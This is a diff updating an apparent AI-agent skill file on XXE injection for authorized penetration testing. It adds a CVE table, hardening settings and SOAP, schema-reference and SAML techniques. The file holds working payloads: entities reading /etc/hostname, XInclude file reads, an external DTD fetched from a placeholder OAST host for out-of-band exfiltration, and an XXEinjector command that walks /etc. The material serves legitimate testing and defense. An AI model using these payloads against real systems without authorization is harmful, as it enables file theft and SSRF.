@@ -1,8 +1,8 @@
 ---
 name: godmode-xxe
 description: "XML external entity injection for authorized web and API testing: detect and exploit classic in-band, error-based, blind, and out-of-band (OOB) XXE for file read, SSRF, and data exfiltration. Covers general vs parameter entities, external DTD exfiltration, OOB over DNS/HTTP (OAST), error-based leakage, XInclude (when you don't control the DOCTYPE), and XXE in file/document formats — SVG, DOCX/XLSX/office OOXML, SOAP, SAML/SSO responses, RSS, and SVG uploads. Includes billion-laughs/DoS notes (gated) and local DTD reuse for exfil when outbound is blocked. Load whenever the app parses XML you influence — API bodies (XML/SOAP), SAML/SSO assertions, file uploads (SVG/DOCX/XLSX), config imports, or any `Content-Type: application/xml`/`text/xml` endpoint."
-version: "1.1.0"
-last_verified: "2026-12-25"
+version: "1.2.0"
+last_verified: "2026-12-31"
 category: web
 surface: "Web application / API / XML parser"
 severity: high
@@ -31,6 +31,7 @@ cwe:
   - CWE-827
 owasp:
   - "A05:2021"
+  - "A02:2025"
   - "WSTG-INPV-07"
 capec:
   - CAPEC-201
@@ -39,12 +40,15 @@ tools:
   - interactsh
   - xxeinjector
   - oxml-xxe
+  - docem
 prerequisites:
   - godmode-rules-of-engagement
 related:
   - godmode-ssrf
   - godmode-rce
   - godmode-sqli
+  - godmode-saml
+  - godmode-deserialization
 authorization: required
 sources:
   - title: "PortSwigger Web Security Academy — XML external entity (XXE) injection"
@@ -96,6 +100,29 @@ sources:
   - title: "PT Swarm — Impossible XXE in PHP (parameter-entity filter & XML_PARSE_NONET bypass)"
     url: "https://swarm.ptsecurity.com/impossible-xxe-in-php/"
     kind: research
+  - title: "XBOW — Akamai CloudTest XXE (CVE-2025-49493, SOAP, error-based via external DTD)"
+    url: "https://www.xbow.com/blog/xbow-akamai-cloudtest-xxe"
+    date: "2025-06-30"
+    kind: research
+  - title: "CVE record — CVE-2025-58360 (GeoServer WMS GetMap XXE)"
+    url: "https://www.cve.org/CVERecord?id=CVE-2025-58360"
+    date: "2025-11-25"
+    kind: cve
+  - title: "CVE record — CVE-2025-30220 (GeoTools gt-xsd-core external schema XXE)"
+    url: "https://www.cve.org/CVERecord?id=CVE-2025-30220"
+    date: "2025-06-10"
+    kind: cve
+  - title: "CVE record — CVE-2026-41066 (lxml iterparse()/ETCompatXMLParser() default XXE)"
+    url: "https://www.cve.org/CVERecord?id=CVE-2026-41066"
+    date: "2026-04-24"
+    kind: cve
+  - title: "XXEinjector (README: Ruby XXEinjector.rb and Python 3 XXEinjector.py)"
+    url: "https://github.com/enjoiz/XXEinjector"
+    kind: tool
+  - title: "W3C — SOAP Version 1.2 Part 1 (a SOAP message must not contain a document type declaration)"
+    url: "https://www.w3.org/TR/soap12-part1/"
+    date: "2007-04"
+    kind: standard
   - title: "GoSecure — Exploitation of XXE using local DTD files"
     url: "https://gosecure.net/blog/2019/07/16/automating-local-dtd-discovery-for-xxe-exploitation/"
     kind: research
@@ -162,6 +189,9 @@ Decision tree:
 - No reflection anywhere, app parses silently → **blind/OOB**; use external DTD.
 - DOCTYPE stripped/blocked but one value is XML-reflected → **XInclude**.
 - `php://filter`/`expect`/`jar:` schemes available → extended read/RCE pivots (PHP/Java).
+- Entities resolve but **no HTTP callback** → do not conclude "safe": libxml2 2.13+ builds may ship without the built-in HTTP client, and egress may be filtered; switch to error-based or local-DTD before giving up.
+- **JSON API** → resend the same body as XML with `Content-Type: application/xml`; some frameworks bind either format.
+- **Import / upload / indexing features** → parsing may happen later in a worker; keep the OAST listener open.
 
 ---
 
@@ -256,10 +286,31 @@ When you only control a value that the server places into its *own* XML (so you 
 unzip doc.docx -d d/                        # edit d/word/document.xml (add DOCTYPE+entity at top)
 # or use oxml_xxe to inject into the relevant part, then rezip:
 (cd d && zip -r ../evil.docx .)
-# SOAP body
-<soap:Body><!DOCTYPE r [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]><r>&xxe;</r></soap:Body>
-# SAML: decode SAMLResponse (base64/inflate), inject DOCTYPE+entity in the assertion, re-encode
+# SAML: decode SAMLResponse (base64/inflate), put the DOCTYPE in the prolog before the root element, re-encode
 ```
+
+**SOAP.** A DOCTYPE is only legal in the document prolog, before the root element, so `<soap:Body><!DOCTYPE ...>` is malformed XML and fails before any entity is resolved. The SOAP 1.1 and 1.2 specs also say a SOAP message must not contain a DTD, so compliant stacks reject it. XXE in SOAP therefore lives in three places:
+
+```xml
+<!-- 1. Prolog DOCTYPE before the Envelope: works where the envelope is parsed by a DTD-enabled parser
+        despite the spec (e.g. Akamai CloudTest CVE-2025-49493, error-based via an external DTD) -->
+<?xml version="1.0"?>
+<!DOCTYPE soap:Envelope [ <!ENTITY xxe SYSTEM "file:///etc/hostname"> ]>
+<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+  <soap:Body><getUser><id>&xxe;</id></getUser></soap:Body>
+</soap:Envelope>
+<!-- 2. An XML document passed as a string inside a Body element (escaped or CDATA) that the service
+        parses a second time: the inner document carries its own prolog DOCTYPE -->
+<soap:Body><importXml><data><![CDATA[<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><r>&xxe;</r>]]></data></importXml></soap:Body>
+<!-- 3. No DOCTYPE at all: XInclude inside a Body element, if the stack processes XInclude -->
+<id xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/hostname"/></id>
+```
+
+For .NET SOAP *client* proxies built from attacker WSDLs (file write via `soap:address`), see SOAPwn in `godmode-rce`.
+
+### Schema-reference XXE / SSRF (DOCTYPE blocked)
+
+If DTDs are refused but the service validates documents against schemas, point `xsi:schemaLocation` / `xsi:noNamespaceSchemaLocation` or an `xs:import schemaLocation` at your OAST host. GeoTools `gt-xsd-core` (CVE-2025-30220) resolved external schemas without the configured `EntityResolver`, giving XXE and SSRF in GeoServer and GeoNetwork.
 
 ### DoS (billion laughs) — gated, do not run on production
 
@@ -277,10 +328,14 @@ Keep dated and sourced; verify versions against vendor advisories before reporti
 
 | Date | Technique / CVE | Applies to | Notes / Source |
 |---|---|---|---|
+| 2026-04 | **CVE-2026-41066 — lxml `iterparse()` / `ETCompatXMLParser()` default `resolve_entities=True`** | lxml < 6.1.0 | local file read even though `XMLParser()` has defaulted to `resolve_entities='internal'` since lxml 5.0; fix: 6.1.0 or set `resolve_entities=False`/`'internal'` — CVE record |
+| 2025-11 | **CVE-2025-58360 — GeoServer WMS `GetMap` unauth XXE** | GeoServer < 2.25.6, 2.26.0 to < 2.26.2 | XML body to `/geoserver/wms`; CISA KEV added 2025-12-11 — CVE record (CISA ADP) |
+| 2025-06 | **CVE-2025-30220 — XXE via external XML schema** | GeoTools `gt-xsd-core`; GeoServer < 2.25.7, 2.26.0 to < 2.26.3, 2.27.0; GeoNetwork < 4.2.13, 4.4.0 to < 4.4.8 | `Schemas` class ignored the configured `EntityResolver` — CVE record |
+| 2025-06 | **CVE-2025-49493 — Akamai CloudTest SOAP XXE** | CloudTest before 60 2025.06.02 (build 12988) | worked example: in-band and CDATA attempts failed, OAST showed the DTD fetch, the error-based external-DTD pattern leaked the file — XBOW write-up |
 | 2025-08 | **CVE-2025-54988 — XXE via PDF XFA (XML Forms Architecture)** | Apache Tika `tika-parser-pdf-module` 1.13–3.2.1 (pdf-module from 2.0.0) | A crafted XFA section in a PDF reaches the XML parser → XXE file read/SSRF; fix 3.2.2; reporters: Amazon (Jain/Shafranovich) — oss-security / Apache advisory. **The new attack surface is a non-XML file (PDF) carrying XML.** |
-| 2025-11 | **CVE-2025-66516 — XXE (superset of CVE-2025-54988)** | Apache Tika `tika-core` 1.13–3.2.1, `tika-parsers` 1.13–1.28.5 | Maintainers found the XFA/legacy-parser XXE reaches beyond the pdf module; fix `tika-core` 3.2.2 — Apache advisory / CSO Online |
-| 2024-02 | **CVE-2024-22024 — SAML XXE (SAMLRequest in `saml-sso.cgi`)** | Ivanti Connect Secure / Policy Secure / ZTA | CVSS 8.3; incorrect fix of CVE-2024-21893; mass-scanned; access to restricted resources — Ivanti / watchTowr / NCSC-IE |
-| 2024-05 | **CVE-2024-30043 — URL-parsing-confusion XXE** | Microsoft SharePoint Server & cloud | File read as Farm Service account, SSRF, NTLM relay; OOB works despite an exception — ZDI |
+| 2025-12 | **CVE-2025-66516 — XXE (superset of CVE-2025-54988)** | Apache Tika `tika-core` 1.13–3.2.1, `tika-pdf-module` 2.0.0–3.2.1, `tika-parsers` 1.13–1.28.5 | Same XFA bug, wider scope: the fix is in `tika-core` 3.2.2, so upgrading only the PDF module leaves you exposed — CVE record / Apache advisory |
+| 2024-02 | **CVE-2024-22024 — SAML XXE** | Ivanti Connect Secure / Policy Secure (9.x, 22.x) / ZTA gateways | CVE record: XXE in the SAML component allows unauthenticated access to certain restricted resources; CVSS 8.3 |
+| 2024-05 | **CVE-2024-30043 — URL-parsing-confusion XXE** | SharePoint Enterprise Server 2016 < 16.0.5448.1000, 2019 < 16.0.10409.20047, Subscription Edition < 16.0.17328.20292 | File read as Farm Service account, SSRF, NTLM relay; OOB works despite an exception — ZDI; Microsoft's CVSS vector is PR:L, so it needs a SharePoint account — CVE record |
 | 2024-06 | **CVE-2024-34102 "CosmicSting" — unauth XXE → RCE** | Adobe Commerce/Magento < 2.4.7-p1 | CVSS 9.8; nested XXE via REST, chained to RCE; mass-exploited in the wild — NVD/vendor |
 | 2024-12 | **CVE-2024-52596 — XXE in SAMLResponse parsing** | SimpleSAMLphp `xml-common` | Untrusted SAML XML triggers XXE; OOB file theft possible — SimpleSAMLphp advisory |
 | 2024-12 | **CVE-2024-52806 — XXE in SAML2 library** | SimpleSAMLphp `saml2` | Same class; fixed 4.6.14 / 5.0.0-alpha.18 — vendor advisory |
@@ -351,7 +406,9 @@ Match the bypass to what's filtered (DOCTYPE keyword, `SYSTEM`, `file:`, `<!ENTI
   - Java: `factory.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);` and disable external general/parameter entities.
   - .NET: `XmlReaderSettings.DtdProcessing = DtdProcessing.Prohibit;` (and `XmlResolver = null`).
   - PHP (libxml): avoid `LIBXML_NOENT`/`LIBXML_DTDLOAD`; on old libxml call `libxml_disable_entity_loader(true)`.
-  - Python: use `defusedxml` instead of stdlib `xml.*`.
+  - Java (JDK 22+): also `-Djdk.xml.dtd.support=deny`; the JDK defaults for `javax.xml.accessExternalDTD` / `accessExternalSchema` / `accessExternalStylesheet` are `all`, so set them to `""`.
+  - PHP 8.4+: pass `LIBXML_NO_XXE` (libxml2 2.13 `XML_PARSE_NO_XXE`); never combine `LIBXML_NOENT`/`LIBXML_DTDLOAD` with untrusted input.
+  - Python: stdlib Expat does not fetch external entities or DTDs by default (keep Expat current for the DoS fixes); lxml >= 6.1.0 with `resolve_entities=False` and `no_network=True`, and check every `iterparse()` call site (CVE-2026-41066); `defusedxml` remains an option.
 - **Disable XInclude** unless required; if required, restrict resolvable schemes/paths.
 - **Validate uploads** that are secretly XML (SVG/OOXML) with the same hardened parser; strip DOCTYPEs.
 - **Network containment:** block the parser host's outbound egress so OOB/SSRF fails even on a mis-config; enforce IMDSv2 (`godmode-ssrf`).
@@ -368,7 +425,8 @@ Match the bypass to what's filtered (DOCTYPE keyword, `SYSTEM`, `file:`, `<!ENTI
 <!DOCTYPE r [<!ENTITY % ext SYSTEM "http://<id>.oast.site/x.dtd"> %ext;]>
 # 4. no DOCTYPE -> XInclude ; egress blocked -> local DTD reuse
 # 5. file formats -> SVG / DOCX(unzip,inject,rezip) / SAML(decode,inject,encode)
-# 6. automate: python2 XXEinjector.rb --host=<oast> --file=req.txt ...
+# 6. automate (XXEinjector: Ruby XXEinjector.rb, or the equivalent Python 3 XXEinjector.py; FTP is the default OOB)
+#    ruby XXEinjector.rb --host=<your-ip> --file=req.txt --path=/etc --oob=http --phpfilter
 # 7. prove with /etc/hostname or a callback, report parser-hardening fix
 ```
 
@@ -380,11 +438,12 @@ Match the bypass to what's filtered (DOCTYPE keyword, `SYSTEM`, `file:`, `<!ENTI
 - SAML/OOXML need correct re-encoding/re-zipping or the parser rejects the whole document before reaching your entity.
 - OOB exfil can leak large/sensitive files — keep PoCs to small benign files and redact.
 - Billion-laughs is an availability attack — never fire it at production; it can take a service down.
+- A DOCTYPE in a SAMLResponse that the SP rejects may still be parsed: parser differentials (PortSwigger "SAML roulette", 2025-03; "The Fragile Lock", 2025-12) can turn it into a signature bypass — hand off to `godmode-saml`.
 - DNS exfil is constrained by label/length limits and caching — chunk and encode; prefer HTTP OOB when available.
 
 ## Key References
 
-- CWE-611 (XXE), CWE-827 (improper control of document type definition); OWASP A05:2021; WSTG-INPV-07; CAPEC-201; ATT&CK T1190, T1005.
+- CWE-611 (XXE), CWE-827 (improper control of document type definition); OWASP A05:2021 / A02:2025; WSTG-INPV-07; CAPEC-201; ATT&CK T1190, T1005.
 - PortSwigger Web Security Academy — XXE and Blind XXE — https://portswigger.net/web-security/xxe
 - OWASP WSTG — XML Injection; OWASP XXE Prevention Cheat Sheet — https://owasp.org
 - PayloadsAllTheThings — XXE Injection — https://github.com/swisskyrepo/PayloadsAllTheThings
@@ -392,5 +451,9 @@ Match the bypass to what's filtered (DOCTYPE keyword, `SYSTEM`, `file:`, `<!ENTI
 - CVEs — CVE-2025-54988 / CVE-2025-66516 (Apache Tika PDF/XFA XXE), CVE-2024-34102 (CosmicSting), CVE-2024-22024 (Ivanti SAML XXE), CVE-2024-52596 / CVE-2024-52806 (SimpleSAMLphp), CVE-2024-46455 — see NVD / vendor advisories
 - Apache Tika security advisories — https://tika.apache.org/security.html
 - PT Swarm — Impossible XXE in PHP — https://swarm.ptsecurity.com/impossible-xxe-in-php/
+- XBOW — Akamai CloudTest XXE (2025-06-30) — https://www.xbow.com/blog/xbow-akamai-cloudtest-xxe
+- W3C SOAP 1.2 Part 1 — https://www.w3.org/TR/soap12-part1/
+- XXEinjector — https://github.com/enjoiz/XXEinjector
+- CVE records — CVE-2025-58360, CVE-2025-30220, CVE-2025-49493, CVE-2026-41066 — https://www.cve.org/
 - HackTricks — XXE — https://book.hacktricks.xyz/pentesting-web/xxe-xee-xml-external-entity
 - Companion files in this folder: [`arsenal.md`](arsenal.md), [`bypasses.md`](bypasses.md)
